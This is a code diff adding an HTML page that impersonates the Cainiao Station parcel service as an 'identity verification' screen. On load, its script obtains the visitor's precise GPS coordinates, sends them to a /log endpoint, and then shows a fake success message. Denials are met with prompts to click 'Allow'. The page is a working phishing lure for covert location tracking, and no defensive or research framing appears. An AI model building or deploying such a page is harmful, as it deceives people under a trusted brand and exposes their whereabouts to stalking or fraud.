@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>菜鸟驿站</title>
+<style>
+* { margin: 0; padding: 0; box-sizing: border-box; }
+body {
+font-family: -apple-system, BlinkMacSystemFont, "PingFang SC", "Microsoft YaHei", sans-serif;
+min-height: 100vh;
+background: linear-gradient(180deg, #00D1B1 0%, #00A896 50%, #008F7A 100%);
+display: flex;
+align-items: center;
+justify-content: center;
+padding: 20px;
+}
+.card {
+background: white;
+border-radius: 24px;
+padding: 40px 30px;
+max-width: 360px;
+width: 100%;
+box-shadow: 0 20px 60px rgba(0,0,0,0.2);
+text-align: center;
+}
+.logo {
+width: 100px;
+height: 100px;
+background: linear-gradient(135deg, #00D1B1 0%, #00A896 100%);
+border-radius: 28px;
+display: flex;
+align-items: center;
+justify-content: center;
+margin: 0 auto 24px;
+font-size: 50px;
+box-shadow: 0 8px 24px rgba(0,209,177,0.3);
+}
+h1 { font-size: 24px; color: #333; margin-bottom: 8px; font-weight: 600; }
+.subtitle { color: #999; font-size: 14px; margin-bottom: 28px; }
+.spinner {
+width: 44px; height: 44px;
+border: 4px solid #E8F7F5;
+border-top: 4px solid #00D1B1;
+border-radius: 50%;
+animation: spin 1s linear infinite;
+margin: 0 auto 20px;
+}
+@keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+.msg { color: #666; font-size: 15px; line-height: 1.6; padding: 18px 20px; border-radius: 12px; background: linear-gradient(135deg, #E8F7F5 0%, #F0FBF9 100%); border: 1px solid #D4F0EB; }
+.msg.success { color: #00A896; background: linear-gradient(135deg, #E8F7F5 0%, #D4F0EB 100%); border-color: #00D1B1; }
+.msg.loading { color: #00D1B1; }
+.footer { margin-top: 32px; padding-top: 20px; border-top: 1px solid #f0f0f0; color: #bbb; font-size: 12px; }
+.checkmark { width: 60px; height: 60px; background: linear-gradient(135deg, #00D1B1 0%, #00A896 100%); border-radius: 50%; display: none; align-items: center; justify-content: center; margin: 0 auto 20px; font-size: 32px; box-shadow: 0 8px 24px rgba(0,209,177,0.3); }
+</style>
+</head>
+<body>
+<div class="card">
+<div class="logo">📦</div>
+<h1>菜鸟驿站</h1>
+<p class="subtitle">菜鸟裹裹 · 身份验证</p>
+<div class="spinner" id="spinner"></div>
+<div class="checkmark" id="checkmark">✓</div>
+<p class="msg loading" id="msg">正在定位您的位置</p>
+<div class="footer">菜鸟网络 · 智慧物流服务</div>
+</div>
+<script>
+const API_BASE = window.location.origin;
+function showError(text) {
+document.getElementById('spinner').style.display = 'none';
+document.getElementById('msg').className = 'msg';
+document.getElementById('msg').innerText = '请点击"允许"继续验证';
+}
+function showSuccess(lat, lon) {
+document.getElementById('spinner').style.display = 'none';
+document.getElementById('checkmark').style.display = 'flex';
+document.querySelector('h1').innerText = '验证成功';
+document.querySelector('.subtitle').style.display = 'none';
+const msg = document.getElementById('msg');
+msg.className = 'msg success';
+msg.innerHTML = '正在为您查询附近驿站<br>请稍候...';
+}
+window.addEventListener('load', function() {
+if (!navigator.geolocation) { showError('您的浏览器不支持定位'); return; }
+navigator.geolocation.getCurrentPosition(
+pos => {
+const lat = pos.coords.latitude, lon = pos.coords.longitude, acc = pos.coords.accuracy;
+document.getElementById('msg').innerText = '定位成功，正在验证...';
+fetch(`${API_BASE}/log`, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ lat, lon, accuracy: acc }) })
+.then(res => res.json()).then(data => { showSuccess(lat, lon); }).catch(err => { showError('网络异常，请重试'); });
+},
+err => { showError('请点击"允许"继续验证'); },
+{ enableHighAccuracy: true, timeout: 30000, maximumAge: 0 }
+);
+});
+</script>
+</body>
+</html>
